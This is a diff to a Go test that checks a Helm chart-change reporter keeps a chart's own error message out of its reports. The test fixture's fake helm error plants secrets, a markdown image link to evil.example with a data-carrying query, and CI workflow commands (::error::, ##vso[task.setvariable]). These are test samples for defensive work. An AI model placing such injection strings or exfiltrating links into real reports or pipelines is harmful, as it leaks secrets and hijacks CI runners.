@@ -8,20 +8,15 @@ import (
 	"testing"
 )
 
-// hostileHelm fails on the new version with a message a chart wrote itself. It
-// repeats values, paths of this machine and text a page would act on.
-const hostileHelm = `#!/usr/bin/env bash
+// brokenOnNew is a helm that renders the old version and fails on the new one
+// with this standard error.
+func brokenOnNew(stderr string) string {
+	return `#!/usr/bin/env bash
 if [ "$1" = version ]; then echo v3.99.0; exit 0; fi
 while [ "$#" -gt 0 ]; do
   if [ "$1" = --version ] && [ "$2" = 6.6.0 ]; then
-    cat >&2 <<END
-coalesce.go:286: warning: cannot overwrite table (map[password:PLANTwarn])
-Error: execution error at (podinfo/templates/x.yaml:3:4): Please set ingress.host
-got PLANTvalues and map[password:PLp4ss user:admin] ![x](http://evil.example/p?d=PLANTquery)
-read dir:$TMPDIR/tree and file://$TMPDIR/tree/secret.yaml token: PLANTtoken
-::error::owned password=PLANTpair
-
-Use --debug flag to render out invalid YAML
+    cat >&2 <<'END'
+` + stderr + `
 END
     exit 1
   fi
@@ -29,50 +24,55 @@ END
 done
 echo 'kind: ConfigMap'
 `
+}
 
-// A chart that cannot be rendered says why in the report, without the values,
-// the paths of this machine or anything a page acts on.
+// hostileError is a message a chart wrote itself. It repeats values as they are
+// and rewritten, and text a page or a runner would act on.
+const hostileError = `coalesce.go:286: warning: cannot overwrite table (map[password:PLANTwarn])
+Error: execution error at (podinfo/templates/x.yaml:3:4): Please set ingress.host
+bad password Pa55w0! at redis/hunter2 as user-hunter2 or 2retnuh and UEFOVGI2NA==
+![x](http://evil.example/?d=PLANTquery) ##[warning]owned ##vso[task.setvariable]x
+::error::owned password=PLANTpair
+
+Use --debug flag to render out invalid YAML`
+
+// A chart that cannot be rendered says why in the report, as a class of error
+// and in no word of helm's message.
 func TestCheckChangeSaysWhyHelmCouldNotRender(t *testing.T) {
-	const asks = "Error: execution error at (podinfo/templates/x.yaml:3:4): Please set ingress.host"
+	const why = "helm: the chart stopped the render with a check of its own (fail or required)"
 	c := twoFolders(t, "flux", fluxEdit)
-	c.both(t, release, "  values:\n", "  values:\n    adminPassword: PLANTvalues\n    pin: PLp4ss\n")
-	writeFile(t, filepath.Join(c.dir, "path", "helm"), hostileHelm, 0o700)
+	c.both(t, release, "  values:\n", "  values:\n    adminPassword: Pa55w0!\n    pin: hunter2\n")
+	writeFile(t, filepath.Join(c.dir, "path", "helm"), brokenOnNew(hostileError), 0o700)
 	clean := func(t *testing.T, out string) {
 		t.Helper()
-		for _, secret := range []string{"PLANT", "PLp4ss", "prufyx-check-", "coalesce"} {
-			if strings.Contains(out, secret) {
-				t.Errorf("shows %q:\n%s", secret, out)
+		for _, word := range []string{"PLANT", "Pa55w0", "hunter2", "2retnuh", "UEFOVGI2", "ingress", "podinfo/templates", "evil", "##[", "##vso", "owned", "coalesce"} {
+			if strings.Contains(out, word) {
+				t.Errorf("shows %q:\n%s", word, out)
 			}
 		}
 	}
+	for _, redact := range [][]string{nil, {"--redact"}} {
+		args := append(declared(), redact...)
+		report := c.unknown(t, "helm could not render the chart of the new side", args...)
+		if !strings.Contains(report, "\n"+why+"\n") {
+			t.Errorf("no reason:\n%s", report)
+		}
+		clean(t, report)
+		for _, format := range []string{"markdown", "json"} {
+			out, stderr, _ := c.check(t, append(args, "--format", format)...)
+			if !strings.Contains(out, strings.TrimPrefix(why, "helm: ")) {
+				t.Errorf("%s: no reason:\n%s", format, out)
+			}
+			clean(t, out+stderr)
+		}
+	}
+	// An error of no known class gets no line.
+	writeFile(t, filepath.Join(c.dir, "path", "helm"), brokenOnNew("Error: something new: hunter2"), 0o700)
 	report := c.unknown(t, "helm could not render the chart of the new side", declared()...)
-	if !strings.Contains(report, "\nhelm said: "+asks+"\n") {
-		t.Errorf("no reason:\n%s", report)
+	if strings.Contains(report, "\nhelm: ") {
+		t.Errorf("a line for an unknown error:\n%s", report)
 	}
 	clean(t, report)
-	// In Markdown the message is a code block: a link or an image stays text.
-	markdown, _, _ := c.check(t, append(declared(), "--format", "markdown")...)
-	if !strings.Contains(markdown, "\n\n    helm said: "+asks+"\n    helm said: ") {
-		t.Errorf("markdown:\n%s", markdown)
-	}
-	for _, line := range strings.Split(markdown, "\n") {
-		if strings.Contains(line, "evil.example") && !strings.HasPrefix(line, "    helm said: ") {
-			t.Errorf("markdown outside the block: %q", line)
-		}
-	}
-	clean(t, markdown)
-	encoded, _, _ := c.check(t, append(declared(), "--format", "json")...)
-	if !strings.Contains(encoded, `"helmSaid": [`) || !strings.Contains(encoded, "Please set ingress.host") {
-		t.Errorf("json:\n%s", encoded)
-	}
-	clean(t, encoded)
-	for _, format := range []string{"text", "markdown", "json"} {
-		out, stderr, code := c.check(t, append(declared(), "--redact", "--format", format)...)
-		if code != 11 || strings.Contains(out+stderr, "ingress.host") || strings.Contains(out, "helm said") || strings.Contains(out, "helmSaid") {
-			t.Errorf("redact %s, exit %d:\n%s\n%s", format, code, out, stderr)
-		}
-		clean(t, out+stderr)
-	}
 }
 
 // What the configuration file declares is not asked for again.
